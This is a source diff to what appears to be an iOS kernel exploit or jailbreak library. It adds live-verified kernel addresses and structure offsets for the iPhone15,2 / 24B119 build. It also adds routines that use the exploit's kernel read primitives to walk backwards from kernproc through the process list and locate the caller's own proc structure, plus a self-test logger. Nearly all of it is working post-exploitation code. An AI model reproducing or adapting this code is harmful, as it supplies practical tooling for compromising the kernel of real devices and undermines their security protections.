@@ -5,6 +5,11 @@
 // runtime 0xfffffff050758200 - slide 0x45a98000 = 0xfffffff00acc0200.
 #define RC_ALLPROC_STATIC 0xfffffff00acc0200ULL
 
+// iPhone15,2 / 24B119: static kernproc pointer slot (verified live by the
+// KERNEL PEEK and REMOTE CALL PREFLIGHT runs).  kernproc.p_list.le_prev walks
+// backwards through allproc; no static allproc address is known for 24B119.
+#define RC_KERNPROC_SLOT_24B119 0xfffffff007c6f380ULL
+
 // 39-bit kernel VA canonicalization used across the exploit (data-PAC bits
 // live above bit 38).
 #define RC_KPTR_MASK 0x7FFFFFFFFFULL
@@ -23,7 +28,11 @@ void rc_compat_init(uint64_t slide)
 {
     memset(&gSystemInfo, 0, sizeof(gSystemInfo));
     gSystemInfo.kernelConstant.slide = slide;
+#if defined(RC_TARGET_24B119)
+    gSystemInfo.kernelSymbol.allproc = 0;
+#else
     gSystemInfo.kernelSymbol.allproc = RC_ALLPROC_STATIC;
+#endif
 
     // struct proc (24B156; task = proc + sizeof(proc) since iOS 16)
     gSystemInfo.kernelStruct.proc.pid = 0x60;
@@ -33,7 +42,11 @@ void rc_compat_init(uint64_t slide)
     gSystemInfo.kernelStruct.task.itk_space = 0x310;
     gSystemInfo.kernelStruct.task.map = 0x28;
     gSystemInfo.kernelStruct.task.threads = 0x50;
+#if defined(RC_TARGET_24B119)
+    gSystemInfo.kernelStruct.task.exc_guard = 0x614;
+#else
     gSystemInfo.kernelStruct.task.exc_guard = 0x5ec;
+#endif
 
     // struct _vm_map / pmap
     gSystemInfo.kernelStruct.vm_map.pmap = 0x58;
@@ -120,13 +133,46 @@ uint64_t proc_task(uint64_t proc)
 // Our own proc is near the HEAD of allproc (LIST_INSERT_HEAD), so this walk is
 // short.  A single 8-byte-aligned read covers p_list.le_next (0x0) and p_pid
 // (0x60); retries absorb transient carrier failures.
+uint64_t rc_kernproc(void)
+{
+#if defined(RC_TARGET_24B119)
+    uint64_t slot = RC_KERNPROC_SLOT_24B119 +
+        gSystemInfo.kernelConstant.slide;
+    uint64_t p = kread_ptr(slot);
+    return RCKernelPtr(p) ? p : 0;
+#else
+    return 0;
+#endif
+}
+
 uint64_t proc_self(void)
 {
     static uint64_t cached = 0;
     if (cached) return cached;
+    uint32_t want = (uint32_t)getpid();
+#if defined(RC_TARGET_24B119)
+    // No static allproc for 24B119.  Walk kernproc's le_prev chain backwards;
+    // self was ~130-210 procs from kernproc in live runs.  A prev is a proc
+    // only when prev->le_next == cur and its pid is sane.
+    uint64_t cur119 = rc_kernproc();
+    if (cur119) {
+        for (int i = 0; i < 4096; i++) {
+            uint64_t prev = kread_ptr(cur119 + 8);
+            if (!RCKernelPtr(prev)) break;
+            if (kread64(prev) != cur119) break;
+            uint32_t pid = kread32(prev + 0x60);
+            if (pid == want) {
+                cached = prev;
+                return cached;
+            }
+            if (pid == 0 || pid > 200000) break;
+            cur119 = prev;
+        }
+    }
+    return 0;
+#endif
     uint64_t allproc = ksymbol(allproc);
     if (!allproc) return 0;
-    uint32_t want = (uint32_t)getpid();
     uint64_t cur = kread_ptr(allproc);
     for (int i = 0; cur && i < 4096; i++) {
         uint8_t buf[0x68];
@@ -178,3 +224,40 @@ uint64_t task_get_ipc_port_kobject(uint64_t task, mach_port_t port)
 
 void jbinfo_initialize_boot_constants(void) {}
 void libjailbreak_translation_init(void) {}
+
+static NSFileHandle *gRCLogHandle;
+
+static NSString *RCLogPath(void)
+{
+    return [NSHomeDirectory()
+        stringByAppendingPathComponent:@"Documents/rc-self-test.log"];
+}
+
+void RCResetLog(void)
+{
+    gRCLogHandle = nil;
+    [NSFileManager.defaultManager createFileAtPath:RCLogPath()
+                                          contents:nil
+                                        attributes:nil];
+}
+
+void RCLogLine(NSString *line)
+{
+    static dispatch_once_t once;
+    if (!gRCLogHandle) {
+        if (![NSFileManager.defaultManager fileExistsAtPath:RCLogPath()]) {
+            [NSFileManager.defaultManager createFileAtPath:RCLogPath()
+                                                  contents:nil
+                                                attributes:nil];
+        }
+        gRCLogHandle = [NSFileHandle fileHandleForWritingAtPath:RCLogPath()];
+        [gRCLogHandle seekToEndOfFile];
+    }
+    (void)once;
+    NSData *data = [[line stringByAppendingString:@"\n"]
+        dataUsingEncoding:NSUTF8StringEncoding];
+    @try {
+        [gRCLogHandle writeData:data];
+    } @catch (__unused NSException *exception) {
+    }
+}
